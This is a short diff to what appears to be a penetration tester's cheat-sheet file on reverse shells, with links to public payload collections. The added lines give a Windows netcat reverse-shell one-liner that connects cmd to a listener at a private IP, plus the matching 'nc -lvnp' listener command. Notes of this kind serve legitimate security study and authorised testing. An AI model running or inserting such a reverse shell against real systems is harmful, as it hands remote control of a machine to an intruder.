@@ -5,6 +5,10 @@ PAYLOAD ALL THE THINGS REVERSE: https://swisskyrepo.github.io/InternalAllTheThin
 MISC. SHELLS 1: https://highon.coffee/blog/reverse-shell-cheat-sheet/
 
 ===WINDOWS shells===
+REGULAR SHELL
+ncat.exe 192.168.0.104 4242 -e cmd
+(generic listener: nc -lvnp 4242)
+
 RUNNING a CMD command in POWERSHELL
 cmd.exe /c "<command"
 
